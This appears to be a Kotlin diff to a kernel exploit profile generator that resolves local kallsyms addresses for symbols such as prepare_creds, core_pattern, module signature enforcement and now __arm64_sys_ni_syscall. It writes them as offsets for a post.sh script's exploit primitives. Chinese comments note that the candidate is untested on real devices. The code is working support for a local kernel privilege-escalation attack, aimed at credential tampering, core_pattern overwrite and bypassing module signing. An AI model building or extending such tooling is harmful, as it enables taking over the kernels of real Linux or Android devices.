@@ -73,6 +73,7 @@ internal object Ek53361Gen {
         val creds = sym["prepare_creds"] ?: return null
         val skb = sym["sock_alloc_send_pskb"] ?: return null
         val target = sym["core_pattern"] ?: return null
+        val doNi = sym["__arm64_sys_ni_syscall"] ?: return null
         // （6.6.139-g160d27 就没有，说明那份配置根本没编 CONFIG_MODULE_SIG_FORCE 的 param）。
         // 有就写进 profile，没有就不写 —— post.sh 读到空会打 SIG_PRIM=no_anchor 并跳过原语，
         // 绝不会拿着 0 地址去写。
@@ -86,6 +87,7 @@ internal object Ek53361Gen {
             "cred_alloc_link" to hex(dynCred ?: (creds + 0x20)),
             "skbdata_link" to hex(dynSkb ?: (skb + 0x78)),
             "target_link" to hex(target + 0xf4),
+            "do_ni_syscall_link" to hex(doNi),
         )
         if (sigEnf != null) repl["sig_enforce_link"] = hex(sigEnf)
         val sb = StringBuilder(base.length + 512)
@@ -94,16 +96,19 @@ internal object Ek53361Gen {
             .append("五处绝对地址来自本机 kallsyms；不计为已支持。\n")
         sb.append("# 本候选未真机验证：tested=false，不能按已支持/已实测内核对待。\n")
         var sawSig = false
+        var sawDoNi = false
         for (line in base.lineSequence()) {
             if (line.isBlank() || line.startsWith("#")) continue
             val k = line.substringBefore('=')
             if (k == "sig_enforce_link") sawSig = true
+            if (k == "do_ni_syscall_link") sawDoNi = true
             val v = repl[k]
             if (v == null && k == "sig_enforce_link") continue  // 本机没这个符号：整行删掉
             sb.append(k).append('=').append(v ?: line.substringAfter('=')).append('\n')
         }
         // 模板里没这一行（6.6/6.12 两份模板都没有）但本机有符号时补上
         if (sigEnf != null && !sawSig) sb.append("sig_enforce_link=").append(hex(sigEnf)).append('\n')
+        if (!sawDoNi) sb.append("do_ni_syscall_link=").append(hex(doNi)).append('\n')
         return sb.toString()
     }
 
